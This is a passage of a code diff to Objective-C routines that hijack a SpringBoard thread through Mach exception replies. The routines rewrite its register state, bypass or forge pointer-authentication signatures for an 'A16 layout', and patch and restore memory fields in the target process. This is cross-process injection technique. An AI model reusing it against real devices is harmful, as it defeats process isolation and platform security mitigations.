             firstException.state.flags]);
         goto cleanup;
@@ -2977,7 +3231,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
 
     RCDuoThreadState callState = firstException.state;
     uint64_t signedPC = 0, signedLR = 0;
-    BOOL noPtrauthDispatch =
+    BOOL noPtrauthDispatch = a16Layout ||
         (callState.flags & RCArmThreadState64NoPtrauth) != 0;
     if (noPtrauthDispatch) {
         signedPC = targetGetpid;
@@ -2992,9 +3246,13 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
                 UINT64_C(0x401), lrModifier, &signedPC, &signedLR,
                 &operationError)) goto cleanup;
     }
-    callState.flags &= ~(RCArmThreadState64IBSignedLR |
-                         RCArmThreadState64KernelSignedPC |
-                         RCArmThreadState64KernelSignedLR);
+    if (a16Layout) {
+        callState.flags = 0;
+    } else {
+        callState.flags &= ~(RCArmThreadState64IBSignedLR |
+                             RCArmThreadState64KernelSignedPC |
+                             RCArmThreadState64KernelSignedLR);
+    }
     callState.pc = signedPC;
     callState.lr = signedLR;
     if (!RCPrepareCrossProcessExceptionReply(
@@ -3018,8 +3276,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     }
     returnExceptionReceived = YES;
     pid_t observedPID = (pid_t)returnException.state.x[0];
-    BOOL validReturnTrap = returnException.exception == EXC_BAD_ACCESS &&
-        returnException.codeCount >= 2 && returnException.code[1] == 0x401;
+    BOOL validReturnTrap = RCExceptionIsReturnTrap(&returnException);
     RCLog(logger,
         @"RC DUO RETURN exception=%u code0=0x%016llx code1=0x%016llx pc=0x%016llx x0=0x%016llx valid=%d",
         returnException.exception,
@@ -3043,9 +3300,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     returnExceptionReplied = !pendingActive;
     if (pendingActive) {
         returnExceptionReceived = YES;
-        validReturnTrap = returnException.exception == EXC_BAD_ACCESS &&
-            returnException.codeCount >= 2 &&
-            returnException.code[1] == UINT64_C(0x401);
+        validReturnTrap = RCExceptionIsReturnTrap(&returnException);
         firstException.state = phaseOriginalState;
     } else {
         returnExceptionReceived = NO;
@@ -3060,11 +3315,12 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     RCDuoThreadState restoreState = validReturnTrap ?
         firstException.state : returnException.state;
     if (validReturnTrap &&
-        (!(restoreState.flags & RCArmThreadState64NoPtrauth) ||
+        ((!a16Layout &&
+          !(restoreState.flags & RCArmThreadState64NoPtrauth)) ||
          !restoreState.pc || restoreState.pc > kDuoUserVAMask ||
          !restoreState.sp || restoreState.sp > kDuoUserVAMask)) {
         operationError = RCError(168,
-            @"final restore state was not the canonical NO_PTRAUTH snapshot");
+            @"final restore state was not the canonical original snapshot");
         goto cleanup;
     }
     if (!RCWrite64(guardWordAddress, originalGuardWord, &operationError,
@@ -3075,7 +3331,8 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
             &operationError)) goto cleanup;
     RCLog(logger,
           @"RC DUO RESTORE fields=exact state=%@ handler=retained",
-          validReturnTrap ? @"no-ptrauth-first-exception" :
+          validReturnTrap ? (a16Layout ? @"a16-original-first-exception" :
+                                         @"no-ptrauth-first-exception") :
                             @"second-exception-verbatim");
     if (!RCReplyException(&returnException, &restoreState, &operationError,
                           @"SpringBoard original state")) goto cleanup;
@@ -3174,8 +3431,14 @@ cleanup:
             RCWrite64(machInfoAddress, originalMachInfo, NULL,
                       @"cleanup mach_exc info") &&
             RCWrite64(codeAddress, originalCode, NULL,
-                      @"cleanup mach_exc code");
-        if (fieldsRestored) guardFieldsPatched = NO;
+                      @"cleanup mach_exc code") &&
+            (!subcodePatched ||
+             RCWrite64(subcodeAddress, originalSubcode, NULL,
+                       @"cleanup mach_exc subcode"));
+        if (fieldsRestored) {
+            guardFieldsPatched = NO;
+            subcodePatched = NO;
+        }
     }
     if (!injectionPatched && guardPatched &&
         (targetParked || !actionsMayBeInstalled) &&
@@ -3216,8 +3479,9 @@ cleanup:
         NSError *replyError = nil;
         const RCDuoThreadState *failureState =
             (targetNoPtrauthEnabled && firstExceptionReceived &&
-             (firstException.state.flags &
-              RCArmThreadState64NoPtrauth)) ?
+             (a16Layout ||
+              (firstException.state.flags &
+               RCArmThreadState64NoPtrauth))) ?
                 &firstException.state : &returnException.state;
         if (RCPrepareCrossProcessExceptionReply(
                 targetThread, targetOriginalOptions, @"failure-return",
